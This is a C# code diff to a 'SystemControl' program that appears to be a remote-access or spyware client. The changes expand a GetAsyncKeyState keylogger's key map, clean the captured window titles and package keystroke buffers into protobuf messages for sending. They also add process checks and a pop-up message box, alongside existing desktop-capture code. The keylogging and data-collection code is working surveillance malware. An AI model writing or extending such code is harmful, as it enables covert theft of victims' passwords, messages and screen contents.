@@ -3,7 +3,7 @@ using System.ComponentModel;
 using System.Diagnostics;
 using System.Diagnostics.Metrics;
 using System.Drawing;
-using System.Management;
+//using System.Management;
 using System.Runtime.InteropServices;
 using System.Security.Cryptography.X509Certificates;
 using System.Text;
@@ -247,6 +247,24 @@ namespace SystemControl
         }
     }
     public class ProcessManagemet {
+        public static bool IsProcessRunning(string processName) {
+            Process[] processes = Process.GetProcessesByName(processName);
+            foreach (Process process in processes)
+            {
+                if (!process.HasExited)
+                    return true;
+            }
+            return false;
+        }
+        public static bool IsProcessRunning(string[] processName)
+        {
+            bool result = true;
+            foreach (string process in processName)
+            {
+                result = result && IsProcessRunning(process);
+            }
+            return result;
+        }
         public static bool CompareProcessWorkingTime(string processName,int seconds) {
             try
             {
@@ -311,15 +329,19 @@ namespace SystemControl
     {
         [DllImport("user32.dll")]
         public static extern int GetAsyncKeyState(Int32 i);
-        private static Dictionary<int, string> keys = new Dictionary<int, string>
+        private static readonly Dictionary<int, string> keys = new Dictionary<int, string>
 {
     { 1, "[Left Click]" },
     { 2, "[Right Click]" },
-    { 8, "[Back]" },
+    { 3, "[Middle Click]" },
+    { 4, "[X1 Mouse]" },
+    { 5, "[X2 Mouse]" },
+    { 8, "[Backspace]" },
     { 9, "[TAB]" },
     { 13, "[Enter]" },
     { 16, "[Shift]" },
-    { 17, "[Ctrl]"},
+    { 17, "[Ctrl]" },
+    { 18, "[Alt]" },
     { 19, "[Pause]" },
     { 20, "[Caps Lock]" },
     { 27, "[Esc]" },
@@ -335,6 +357,8 @@ namespace SystemControl
     { 44, "[Print Screen]" },
     { 45, "[Insert]" },
     { 46, "[Delete]" },
+
+    // Number row 0–9
     { 48, "0" },
     { 49, "1" },
     { 50, "2" },
@@ -345,6 +369,8 @@ namespace SystemControl
     { 55, "7" },
     { 56, "8" },
     { 57, "9" },
+
+    // A–Z
     { 65, "a" },
     { 66, "b" },
     { 67, "c" },
@@ -371,9 +397,12 @@ namespace SystemControl
     { 88, "x" },
     { 89, "y" },
     { 90, "z" },
-    { 91, "[Windows]" },
-    { 92, "[Windows]" },
-    { 93, "[List]" },
+
+    { 91, "[Left Windows]" },
+    { 92, "[Right Windows]" },
+    { 93, "[Menu]" },
+
+    // Numpad digits
     { 96, "0" },
     { 97, "1" },
     { 98, "2" },
@@ -384,11 +413,15 @@ namespace SystemControl
     { 103, "7" },
     { 104, "8" },
     { 105, "9" },
+
+    // Numpad operators
     { 106, "*" },
     { 107, "+" },
     { 109, "-" },
-    { 110, "," },
+    { 110, "." },   // Decimal
     { 111, "/" },
+
+    // F1–F24
     { 112, "[F1]" },
     { 113, "[F2]" },
     { 114, "[F3]" },
@@ -401,16 +434,41 @@ namespace SystemControl
     { 121, "[F10]" },
     { 122, "[F11]" },
     { 123, "[F12]" },
+    { 124, "[F13]" },
+    { 125, "[F14]" },
+    { 126, "[F15]" },
+    { 127, "[F16]" },
+    { 128, "[F17]" },
+    { 129, "[F18]" },
+    { 130, "[F19]" },
+    { 131, "[F20]" },
+    { 132, "[F21]" },
+    { 133, "[F22]" },
+    { 134, "[F23]" },
+    { 135, "[F24]" },
+
     { 144, "[Num Lock]" },
     { 145, "[Scroll Lock]" },
-    { 160, "[Shift]" },
-    { 162, "[Ctrl]" },
-    { 163, "[Ctrl]" },
-    { 164, "[Alt]" },
-    { 165, "[Alt]" },
+
+    // Shift / Ctrl / Alt (L/R)
+    { 160, "[Left Shift]" },
+    { 161, "[Right Shift]" },
+    { 162, "[Left Ctrl]" },
+    { 163, "[Right Ctrl]" },
+    { 164, "[Left Alt]" },
+    { 165, "[Right Alt]" },
+
+    // OEM keys (symbols on keyboard)
     { 186, ";" },
+    { 187, "=" },
     { 188, "," },
+    { 189, "-" },
     { 190, "." },
+    { 191, "/" },
+    { 192, "`" },
+    { 219, "[" },
+    { 220, "\\" },
+    { 221, "]" },
     { 222, "'" },
     { 226, "\\" }
 };
@@ -444,7 +502,7 @@ namespace SystemControl
                     {
                         if (ableToSend.Value)
                         {
-                            message.ProtobufData = new UsingProtobuf.KeyLoggerOutputt(condition, "KeyLog()", SendWindowName, buffer).ToByteArray();
+                            message.ProtobufData = new UsingProtobuf.KeyLoggerOutputt(condition, "KeyLog()", SendWindowName.Replace("?",""), buffer).ToByteArray();
                             messages.Add(message);
                             buffer = "";
                             ableToSend.Value = false;
@@ -486,7 +544,8 @@ namespace SystemControl
     }
     public class ProgramWindow
     {
-
+        [DllImport("user32.dll", SetLastError = true)]
+        static extern int MessageBoxTimeout(IntPtr hWnd, String text, String caption, uint type, Int16 wLanguageId, Int32 milliseconds);
 
         [DllImport("user32.dll")]
         static extern IntPtr GetForegroundWindow();
@@ -509,7 +568,11 @@ namespace SystemControl
         [DllImport("user32.dll")]
         private static extern IntPtr GetWindowRect(IntPtr hWnd, ref Rect rect);
         
-
+        public static ProtobufMessage ShowMessageBox(string text, string Title = "Message")
+        {
+            MessageBoxTimeout(0, text, Title, 0x30, 0, 5000);
+            return new ProtobufMessage() { ProtobufType = null, ProtobufData = null };
+        }
 
         private static Image CaptureDesktop()
         {
